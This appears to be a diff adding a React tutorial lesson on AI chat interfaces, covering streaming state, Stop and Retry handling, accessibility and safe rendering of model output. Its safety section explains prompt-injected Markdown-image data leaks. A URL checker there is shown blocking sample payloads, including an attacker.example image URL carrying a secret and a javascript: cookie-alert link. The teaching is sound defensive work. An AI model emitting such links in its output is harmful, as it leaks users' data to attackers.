@@ -2,9 +2,538 @@
 title: "Building AI User Interfaces"
 description: "Streaming chat, loading states and errors in React."
 icon: AppWindow
-planned: true
 ---
 
-- Streaming text into React
-- Showing progress and tool steps
-- Errors and the stop button
+A normal web request takes a tenth of a second, and it either works or it doesn't. A model's answer takes seconds, arrives in pieces, can fail halfway, can be stopped by the user, and can be wrong. Most UI habits were built for the first kind of request, so AI screens need a few new ones: text that grows while people read it, progress for the slow steps, a Stop button, partial answers that survive errors, and model output that's shown **safely**. This lesson covers those patterns in React. It builds on [Streaming Responses](../llm-apis/streaming.mdx), which covers how the stream gets from the model, through your server, to the browser. The complete app is built in [A Streaming Chat UI in React](../build-it/chat-ui.mdx).
+
+## What makes AI interfaces different
+
+Every difference from a normal request turns into a UI pattern:
+
+| An AI answer... | Unlike a normal request, which... | So the UI needs... |
+| --- | --- | --- |
+| Takes **2 to 30 seconds**, more for reasoning models | Takes well under a second | Something to look at while waiting: streaming text, a typing indicator, progress steps |
+| Arrives **in pieces** | Arrives whole | State that grows piece by piece, and scrolling that follows it |
+| Can **fail halfway** | Works or fails as a whole | Errors that keep the partial text, and a Retry button |
+| Can be **stopped** by the user | Can't usefully be stopped | A Stop button that also stops the model, so you stop paying |
+| Is **untrusted text**, written by a model | Comes from your own code | Safe rendering: no raw HTML, checked links, no images from unknown sites |
+| Can be **wrong** | Is correct, or an error | Sources to check, a way to regenerate, and feedback buttons |
+
+## Give each answer a status
+
+The most useful idea in an AI interface is small: **every assistant message has a status**, and the screen is drawn from it. A message starts as `pending` (sent, no text yet), becomes `streaming` when the first piece arrives, and ends in exactly one final state:
+
+```mermaid
+flowchart LR
+  Pending["pending:<br/>typing indicator"]:::client -->|"first piece"| Streaming["streaming:<br/>text grows"]:::service
+  Streaming --> Done["done:<br/>feedback buttons"]:::service
+  Streaming --> Stopped["stopped:<br/>keep the text"]:::cache
+  Streaming --> Incomplete["incomplete:<br/>cut off by a limit"]:::cache
+  Pending --> Error["error:<br/>keep any text, offer Retry"]:::external
+  Streaming --> Error
+  Pending --> Stopped
+```
+
+One message, as data:
+
+```json
+{ "id": "a7", "role": "assistant", "status": "streaming", "text": "Your order ships", "steps": ["Checking your order"] }
+```
+
+### A small event format from your server
+
+The browser shouldn't receive the model API's raw events. Your server turns them into a few simple events of its own. One JSON object per line, called **NDJSON** (newline-delimited JSON), is easy to send and easy to read:
+
+| Event | Example | What the UI does |
+| --- | --- | --- |
+| `status` | `{"type":"status","text":"Checking your order"}` | Shows a progress step |
+| `delta` | `{"type":"delta","text":" ships today."}` | Adds the text to the message |
+| `done` | `{"type":"done","responseId":"resp_123"}` | Marks it finished, and keeps the ID for feedback |
+| `incomplete` | `{"type":"incomplete","reason":"max_output_tokens"}` | Keeps the text, and says it was cut short |
+| `error` | `{"type":"error","message":"Something went wrong."}` | Keeps the text, shows the error and a Retry button |
+
+A plain text stream, as in the streaming lesson, can't carry a step, an ID or an error. Events can. Server-sent events would work too. NDJSON is just simpler to read from a POST request, because the browser's built-in `EventSource` only makes GET requests.
+
+Applying an event to a message is a **pure function**: it takes the old message and an event, and returns a new message. Pure functions are easy to test, and React needs new objects to notice a change. Here it is, playing three streams:
+
+```js tab="JavaScript" tab-group="lang"
+// Apply one event from the server to one assistant message, and return the new message.
+function applyEvent(message, event) {
+    switch (event.type) {
+        case "status":
+            return { ...message, steps: [...message.steps, event.text] };
+        case "delta":
+            return { ...message, status: "streaming", text: message.text + event.text };
+        case "done":
+            return { ...message, status: "done", responseId: event.responseId };
+        case "incomplete":
+            return { ...message, status: "incomplete" };
+        case "error":
+            return { ...message, status: "error", error: event.message };
+        case "stopped": // made by the browser itself, when the user presses Stop
+            return { ...message, status: "stopped" };
+        default:
+            return message; // an event this version doesn't know: ignore it
+    }
+}
+
+// What the screen shows for one message, as one line of text.
+function show(message) {
+    let line = `[${message.status}]`;
+    if (message.steps.length > 0) line += ` steps: ${message.steps.join(", ")}.`;
+    if (message.text) line += ` "${message.text}"`;
+    if (message.error) line += ` (${message.error})`;
+    return line;
+}
+
+function play(events) {
+    let message = { role: "assistant", text: "", status: "pending", steps: [] };
+    console.log("  " + show(message));
+    for (const event of events) {
+        message = applyEvent(message, event);
+        console.log("  " + show(message));
+    }
+}
+
+console.log("An answer that uses a tool:");
+play([
+    { type: "status", text: "Checking your order" },
+    { type: "delta", text: "Your order" },
+    { type: "delta", text: " ships today." },
+    { type: "done", responseId: "resp_1" },
+]);
+console.log("An answer that breaks halfway:");
+play([
+    { type: "delta", text: "Refunds take" },
+    { type: "error", message: "Something went wrong" },
+]);
+console.log("The user presses Stop:");
+play([{ type: "delta", text: "Once upon a time" }, { type: "stopped" }]);
+// An answer that uses a tool:
+//   [pending]
+//   [pending] steps: Checking your order.
+//   [streaming] steps: Checking your order. "Your order"
+//   [streaming] steps: Checking your order. "Your order ships today."
+//   [done] steps: Checking your order. "Your order ships today."
+// An answer that breaks halfway:
+//   [pending]
+//   [streaming] "Refunds take"
+//   [error] "Refunds take" (Something went wrong)
+// The user presses Stop:
+//   [pending]
+//   [streaming] "Once upon a time"
+//   [stopped] "Once upon a time"
+```
+
+```python tab="Python" tab-group="lang"
+# Apply one event from the server to one assistant message, and return the new message.
+def apply_event(message, event):
+    match event["type"]:
+        case "status":
+            return {**message, "steps": [*message["steps"], event["text"]]}
+        case "delta":
+            return {**message, "status": "streaming", "text": message["text"] + event["text"]}
+        case "done":
+            return {**message, "status": "done", "response_id": event["responseId"]}
+        case "incomplete":
+            return {**message, "status": "incomplete"}
+        case "error":
+            return {**message, "status": "error", "error": event["message"]}
+        case "stopped":  # made by the browser itself, when the user presses Stop
+            return {**message, "status": "stopped"}
+        case _:
+            return message  # an event this version doesn't know: ignore it
+
+
+# What the screen shows for one message, as one line of text.
+def show(message):
+    line = f"[{message['status']}]"
+    if message["steps"]:
+        line += f" steps: {', '.join(message['steps'])}."
+    if message["text"]:
+        line += f' "{message["text"]}"'
+    if message.get("error"):
+        line += f" ({message['error']})"
+    return line
+
+
+def play(events):
+    message = {"role": "assistant", "text": "", "status": "pending", "steps": []}
+    print("  " + show(message))
+    for event in events:
+        message = apply_event(message, event)
+        print("  " + show(message))
+
+
+print("An answer that uses a tool:")
+play([
+    {"type": "status", "text": "Checking your order"},
+    {"type": "delta", "text": "Your order"},
+    {"type": "delta", "text": " ships today."},
+    {"type": "done", "responseId": "resp_1"},
+])
+print("An answer that breaks halfway:")
+play([
+    {"type": "delta", "text": "Refunds take"},
+    {"type": "error", "message": "Something went wrong"},
+])
+print("The user presses Stop:")
+play([{"type": "delta", "text": "Once upon a time"}, {"type": "stopped"}])
+# An answer that uses a tool:
+#   [pending]
+#   [pending] steps: Checking your order.
+#   [streaming] steps: Checking your order. "Your order"
+#   [streaming] steps: Checking your order. "Your order ships today."
+#   [done] steps: Checking your order. "Your order ships today."
+# An answer that breaks halfway:
+#   [pending]
+#   [streaming] "Refunds take"
+#   [error] "Refunds take" (Something went wrong)
+# The user presses Stop:
+#   [pending]
+#   [streaming] "Once upon a time"
+#   [stopped] "Once upon a time"
+```
+
+Notice that the broken answer **keeps** "Refunds take". Throwing away text the user was already reading feels worse than the error itself. And unknown events are ignored, so you can add a new event type on the server without breaking older browser tabs.
+
+## Streaming text into React
+
+In React, the messages live in state, and each event updates the one message it belongs to. The loop that reads the stream is the one from [Streaming Responses](../llm-apis/streaming.mdx#the-browser), plus a line splitter for NDJSON (shown in the [Build It project](../build-it/chat-ui.mdx#step-2-read-the-stream)):
+
+```jsx
+for await (const event of readEvents(response)) {
+    setMessages((prev) => prev.map((m) => (m.id === answerId ? applyEvent(m, event) : m)));
+}
+```
+
+### The stale state trap
+
+This is the classic bug in streaming UIs. The tempting version reads `messages` directly:
+
+```jsx
+// Wrong: `messages` is the array from the render where the request started.
+for await (const event of readEvents(response)) {
+    setMessages(messages.map((m) => (m.id === answerId ? applyEvent(m, event) : m)));
+}
+```
+
+The loop runs inside one function call, so `messages` never changes while it runs: it's the array from the render where `send` started. Every piece is applied to that same old array, so each update replaces the one before. You see only the **last** piece, and anything else that changed meanwhile is lost. The **updater form**, `setMessages((prev) => ...)`, always receives the newest state, so it fixes this. Keep the updater **pure**, too: in development, `<StrictMode>` calls it twice, and an updater that changes `prev` in place shows every piece twice.
+
+### Is one render per piece too many?
+
+React groups state updates that happen at the same moment into one render, called **batching**. But stream pieces usually arrive as separate network events, so expect about **one render per piece**, often 20 to 100 a second. For one growing message, that's fine. It gets slow in two cases, each with a simple fix:
+
+- **The whole chat re-renders on every piece.** Each event creates a new `messages` array, so every message component renders again. Wrap the message component in `React.memo`. The finished messages keep the same objects, so they're skipped, and only the growing one renders.
+- **Each render re-parses a long Markdown answer.** Parsing 3,000 words of Markdown, 50 times a second, adds up. Either collect the pieces and update state once per animation frame, or render the Markdown from a **deferred** copy of the text with `useDeferredValue`, so React keeps typing and scrolling smooth and catches up on the Markdown when it can.
+
+Collecting pieces per frame looks like this:
+
+```jsx
+const pending = useRef("");
+const frame = useRef(0);
+
+// Add a piece to a buffer, and update state at most once per frame (about 60 times a second).
+function addText(answerId, piece) {
+    pending.current += piece;
+    if (frame.current) return; // an update is already scheduled
+    frame.current = requestAnimationFrame(() => {
+        const text = pending.current;
+        pending.current = "";
+        frame.current = 0;
+        setMessages((prev) => prev.map((m) => (m.id === answerId ? { ...m, text: m.text + text } : m)));
+    });
+}
+```
+
+Measure before you add this. For short chat answers, one update per piece is usually smooth enough.
+
+### Scrolling that lets people read
+
+A chat should follow the new text down the screen, until the user **scrolls up** to read something. Then it must stop pulling them back down. The rule: follow only while the user is already near the bottom.
+
+```jsx
+const listRef = useRef(null);
+const stickToBottom = useRef(true);
+
+function handleScroll() {
+    const list = listRef.current;
+    // Within 40 pixels of the bottom counts as "at the bottom".
+    stickToBottom.current = list.scrollHeight - list.scrollTop - list.clientHeight < 40;
+}
+
+useLayoutEffect(() => {
+    if (stickToBottom.current) listRef.current.scrollTop = listRef.current.scrollHeight;
+}, [messages]);
+```
+
+Set `stickToBottom` back to `true` when the user sends a new message. Many apps also show a small "Jump to latest" button while the user is scrolled up.
+
+## Showing progress and tool steps
+
+The worst AI screen is a spinner with no explanation for 20 seconds. Fill the wait, at three levels:
+
+| Wait | What to show |
+| --- | --- |
+| **Before the first piece** | A typing indicator or "Thinking…". For **reasoning models**, which can think for 10 seconds or more before writing, add the seconds passed: "Thinking… 12s" |
+| **During tool calls and retrieval** | A named step: "Searching the docs…", "Checking your order…", "Reading 3 files…" |
+| **Output you can't show until it's whole** | A **skeleton**: grey boxes in the shape of the result, for a table or a card built from JSON. Don't stream raw JSON at people |
+
+Steps come from **your server**, because that's where the work happens. When the model asks for a tool, your server runs it, so it sends a `status` event just before. For tools the provider runs for you, the model API sends its own progress events, and your server turns them into friendly text:
+
+| Model API event (Responses API) | Status to show |
+| --- | --- |
+| `response.created` | "Thinking…" |
+| `response.output_item.added`, with a `function_call` item | Your own label for that tool, for example `get_order` → "Checking your order…" |
+| `response.web_search_call.searching` | "Searching the web…" |
+| `response.file_search_call.searching` | "Searching your files…" |
+| `response.reasoning_summary_text.delta` | A short summary of the model's thinking, if you asked for one with `reasoning: { summary: "auto" }` |
+| `response.output_text.delta` | The answer itself: the steps are over |
+
+Good habits for steps:
+
+- **Write labels for people**, not tool names. "Checking your order", not `get_order({"id": 42})`. Tool arguments can contain private data, and they mean nothing to most users.
+- **Collapse the steps** when the answer starts: "Used 2 tools ▸", which opens to show them. People who care can look, and the answer stays the focus.
+- **Ask before risky actions.** When an agent wants to send an email or issue a refund, the UI shows the action, with Approve and Cancel buttons, and the agent waits. See [Human approval for risky actions](../agents/agent-safety.mdx#human-approval-for-risky-actions).
+
+## Errors, the Stop button and Retry
+
+Errors in a streamed answer come in more shapes than in a normal request:
+
+| What happened | How the browser sees it | What to show |
+| --- | --- | --- |
+| The request failed **before** streaming (rate limit, bad input) | `fetch` resolves with `response.ok` false | "Couldn't send. Retry", and keep the user's text |
+| The model failed **halfway** | An `error` event inside a stream that started with "200 OK" | The partial text, plus the error and Retry |
+| The **network** dropped | `reader.read()` throws | The same as above |
+| The stream **closed with no final event** | The loop ends without `done`, `incomplete` or `error` | Treat it as an error. Don't leave the message "streaming" forever |
+| **Nothing arrives** for too long | Your own timer runs out | A first-token timeout and a gap timeout, then an error. See the [timeouts answer](../../ai-interviews/questions/production.mdx#how-do-you-handle-llm-api-timeouts) |
+| The user pressed **Stop** | `fetch` throws an `AbortError` | "Stopped", with the text kept. **Not** an error |
+
+The Stop button uses an `AbortController`, one per answer:
+
+```jsx
+const controllerRef = useRef(null);
+
+async function streamAnswer(history, answerId) {
+    const controller = new AbortController();
+    controllerRef.current = controller;
+    try {
+        const response = await fetch("/api/chat", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ messages: history }),
+            signal: controller.signal,
+        });
+        // ... read the events, as above
+    } catch (error) {
+        if (error.name === "AbortError") {
+            update(answerId, { type: "stopped" }); // the user asked for this: no error message
+        } else {
+            update(answerId, { type: "error", message: "Couldn't reach the server. Please try again." });
+        }
+    }
+}
+
+const stop = () => controllerRef.current?.abort();
+```
+
+Aborting closes the connection, and your server must notice and **cancel the model call**, or the model keeps writing tokens that you pay for and nobody reads. The [server side](../llm-apis/streaming.mdx#the-server) shows how.
+
+**Retry and regenerate are the same action.** Remove the failed or unwanted answer, and send the history again. Regenerate a good answer, and you get a different one, because the model samples its words. Some apps keep both versions, with arrows to flip between them ("2 of 2"). Two rules for the history you send:
+
+- **Leave out failed answers.** Half an answer that ended in an error confuses the model on the next turn.
+- **Keep stopped answers** that have text. The user read them, and may ask about them.
+
+## Optimistic messages and the input box
+
+Show the user's message on screen **the moment they press Send**, before the server answers. This is called an **optimistic update**: you assume it will work, and fix things up if it doesn't. If the request fails before the answer starts, keep the message, and mark it "Not sent · Retry". Never lose text the user typed.
+
+Smaller habits that make a chat feel right:
+
+- **Give each message an ID made in the browser**, with `crypto.randomUUID()`, so React keys stay stable while the server knows nothing about the message yet.
+- **Send turns into Stop** while an answer streams. Keep the text box usable, so people can type their next question while they read.
+- **Enter sends, Shift+Enter adds a new line.** Ignore Enter while an input method is still composing text (`event.nativeEvent.isComposing`), or people typing Japanese or Chinese send half-finished words.
+- **Don't send twice.** Ignore Send while an answer is streaming.
+
+## Showing model output safely
+
+Models write Markdown: lists, bold text, code blocks, links. People expect it rendered nicely. But the model's text is **untrusted**: it can repeat whatever a user, a web page or a document put into the prompt. See [Prompt Injection](../prompting/prompt-injection.mdx). So:
+
+- **Never** put model output into `dangerouslySetInnerHTML`. A `<script>` or an `onerror` attribute in the answer would run in your page. That's **XSS** (cross-site scripting).
+- **Use a Markdown component** that builds React elements instead of HTML. `react-markdown` shows raw HTML as plain text, and empties `javascript:` links, out of the box.
+- **Check images and links yourself.** A Markdown image makes the browser fetch its URL straight away. An injected `![](https://attacker.example/p.png?data=SECRET)` sends data to an attacker with no click at all. `react-markdown` renders images from any site by default, so add your own rule. See [Data leaks through Markdown images and links](../prompting/prompt-injection.mdx#data-leaks-through-markdown-images-and-links).
+
+The rule, as a function you can test:
+
+```js tab="JavaScript" tab-group="lang"
+const IMAGE_HOSTS = ["docs.example.com"]; // images only from your own sites
+
+// Decide whether a link or image in the model's answer may be shown.
+function checkUrl(url, kind) {
+    let parsed;
+    try {
+        parsed = new URL(url);
+    } catch {
+        return "blocked: not a full URL";
+    }
+    const scheme = parsed.protocol.slice(0, -1); // "https:" -> "https"
+    if (scheme !== "https" && scheme !== "http") {
+        return `blocked: ${scheme} links are not allowed`;
+    }
+    if (kind === "image" && !IMAGE_HOSTS.includes(parsed.hostname)) {
+        return `blocked: images from ${parsed.hostname} are not allowed`;
+    }
+    return `ok: ${parsed.hostname}`;
+}
+
+const examples = [
+    ["link", "https://docs.example.com/refunds"],
+    ["link", "javascript:alert(document.cookie)"],
+    ["link", "/account/delete"],
+    ["image", "https://docs.example.com/chart.png"],
+    ["image", "https://attacker.example/pixel.png?data=SECRET"],
+];
+for (const [kind, url] of examples) {
+    console.log(`${kind} ${url}`);
+    console.log(`  -> ${checkUrl(url, kind)}`);
+}
+// link https://docs.example.com/refunds
+//   -> ok: docs.example.com
+// link javascript:alert(document.cookie)
+//   -> blocked: javascript links are not allowed
+// link /account/delete
+//   -> blocked: not a full URL
+// image https://docs.example.com/chart.png
+//   -> ok: docs.example.com
+// image https://attacker.example/pixel.png?data=SECRET
+//   -> blocked: images from attacker.example are not allowed
+```
+
+```python tab="Python" tab-group="lang"
+from urllib.parse import urlparse
+
+IMAGE_HOSTS = ["docs.example.com"]  # images only from your own sites
+
+
+# Decide whether a link or image in the model's answer may be shown.
+def check_url(url, kind):
+    parsed = urlparse(url)
+    if not parsed.scheme:
+        return "blocked: not a full URL"
+    if parsed.scheme not in ("https", "http"):
+        return f"blocked: {parsed.scheme} links are not allowed"
+    if not parsed.hostname:
+        return "blocked: not a full URL"
+    if kind == "image" and parsed.hostname not in IMAGE_HOSTS:
+        return f"blocked: images from {parsed.hostname} are not allowed"
+    return f"ok: {parsed.hostname}"
+
+
+examples = [
+    ("link", "https://docs.example.com/refunds"),
+    ("link", "javascript:alert(document.cookie)"),
+    ("link", "/account/delete"),
+    ("image", "https://docs.example.com/chart.png"),
+    ("image", "https://attacker.example/pixel.png?data=SECRET"),
+]
+for kind, url in examples:
+    print(f"{kind} {url}")
+    print(f"  -> {check_url(url, kind)}")
+# link https://docs.example.com/refunds
+#   -> ok: docs.example.com
+# link javascript:alert(document.cookie)
+#   -> blocked: javascript links are not allowed
+# link /account/delete
+#   -> blocked: not a full URL
+# image https://docs.example.com/chart.png
+#   -> ok: docs.example.com
+# image https://attacker.example/pixel.png?data=SECRET
+#   -> blocked: images from attacker.example are not allowed
+```
+
+In React, plug the rule into `react-markdown` by giving it your own components for images and links. Browsers only run JavaScript, so this part has no Python version:
+
+```jsx
+import Markdown from "react-markdown";
+
+function SafeImage({ src, alt }) {
+    if (!checkUrl(src, "image").startsWith("ok")) return <span>[image removed]</span>;
+    return <img src={src} alt={alt} />;
+}
+
+function SafeLink({ href, children }) {
+    if (!checkUrl(href, "link").startsWith("ok")) return <span>{children}</span>;
+    // A new tab, no access back to your page, and the real address on hover.
+    return (
+        <a href={href} target="_blank" rel="noopener noreferrer" title={href}>
+            {children}
+        </a>
+    );
+}
+
+function AnswerText({ text }) {
+    return <Markdown components={{ img: SafeImage, a: SafeLink }}>{text}</Markdown>;
+}
+```
+
+A Content Security Policy with an `img-src` rule is a good second layer: even if a bad image slips through, the browser refuses to load it.
+
+**Half-written Markdown** is normal while streaming. A code block that has opened but not closed yet shows the rest of the answer as code for a moment, and `**bold` shows its stars until the closing `**` arrives. It fixes itself as the text completes. Some Markdown components for AI apps close unfinished syntax for you while the text streams.
+
+## Sources and feedback
+
+**Sources.** When an answer comes from documents ([RAG](../rag/what-is-rag.mdx)), show where it came from: make each `[1]` marker clickable, and list the sources cited, with titles and dates. Have the server send the sources as an event, with links **built by your code from source IDs**. Never render a URL the model wrote. The full guidance is in [Showing sources in the UI](../rag/citations.mdx#showing-sources-in-the-ui).
+
+**Feedback.** Thumbs up and down on each finished answer are cheap to add, and they're one of the best quality signals you'll get. Send the `responseId` from the `done` event with the rating, so each vote can be matched to the exact request, prompt version and model in your logs:
+
+```jsx
+function Feedback({ message }) {
+    const [sent, setSent] = useState(null);
+    if (message.status !== "done") return null;
+
+    async function rate(rating) {
+        setSent(rating);
+        await fetch("/api/feedback", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ responseId: message.responseId, rating }),
+        });
+    }
+
+    return (
+        <div>
+            <button type="button" aria-pressed={sent === "up"} onClick={() => rate("up")}>👍</button>
+            <button type="button" aria-pressed={sent === "down"} onClick={() => rate("down")}>👎</button>
+        </div>
+    );
+}
+```
+
+A thumbs down is a good moment to ask "What was wrong?" with a few quick choices. Bad answers found this way become new eval cases: see [Close the loop](../evals/evals-in-ci.mdx#close-the-loop-production-failures-become-eval-cases) and [Logging, Tracing and Monitoring](./observability.mdx).
+
+## Accessibility
+
+Streaming text is hard for screen readers, which read changes out loud:
+
+- **Don't announce every piece.** A live region that changes 50 times a second makes a screen reader stutter. Set `aria-busy="true"` on the message while it streams, which tells assistive tech the content is still changing (support varies between screen readers). Then announce once, through a small `aria-live="polite"` region: "Answer ready."
+- **Keep focus in the text box** after sending, so keyboard users can keep typing. Make Stop, Retry and the feedback buttons real `<button>` elements.
+- **Give buttons that are only icons a label**, with `aria-label` or visible text.
+- **Respect reduced motion.** Turn off typing animations when the user's system asks for less motion (the `prefers-reduced-motion` media query).
+
+## Libraries
+
+You don't have to build all of this by hand. Libraries such as the AI SDK from Vercel give you a `useChat` hook that keeps the messages, reads the stream, and offers stop and regenerate, and component kits add the chat screen around it. They're worth using in real apps. Knowing the patterns underneath tells you what to check in any library: the stale state trap, cancelling on Stop, partial text on errors, and safe Markdown.
+
+## In the interview
+
+"How would you build streaming in a web app?" is [Common Interview Questions #13](../../ai-interviews/common-questions.mdx#q13), and "Streaming vs normal responses" is in [Cost, Speed and Scale](../../ai-interviews/questions/production.mdx#streaming-vs-normal-responses). Strong answers go past "use streaming". They mention the updater form of `setState`, the Stop button that also cancels the model call, partial text kept on errors, and model output treated as untrusted when it's rendered.
+
+<Callout title="Remember this" type="success">
+  - Give every answer a **status**: pending, streaming, then done, stopped, incomplete or error. Draw the screen from it.
+  - Your server sends its **own small events** (status, delta, done, error), one JSON object per line. Apply them with a **pure function**, and ignore unknown events.
+  - Update React state with the **updater form**, `setMessages((prev) => ...)`, or you'll see only the last piece. Use `React.memo` for finished messages, and batch per frame if renders get slow.
+  - **Fill the wait**: a typing indicator, named tool steps written for people, and skeletons for output that must arrive whole.
+  - **Stop** = `AbortController`, shown as "stopped" and not as an error, and the server cancels the model call. **Errors keep the partial text** and offer Retry.
+  - Model output is **untrusted**: no `dangerouslySetInnerHTML`, check link schemes, and allow **images only from your own sites**.
+  - Thumbs up and down carry the **response ID**. Announce "Answer ready" once with `aria-live`, not every word.
+</Callout>
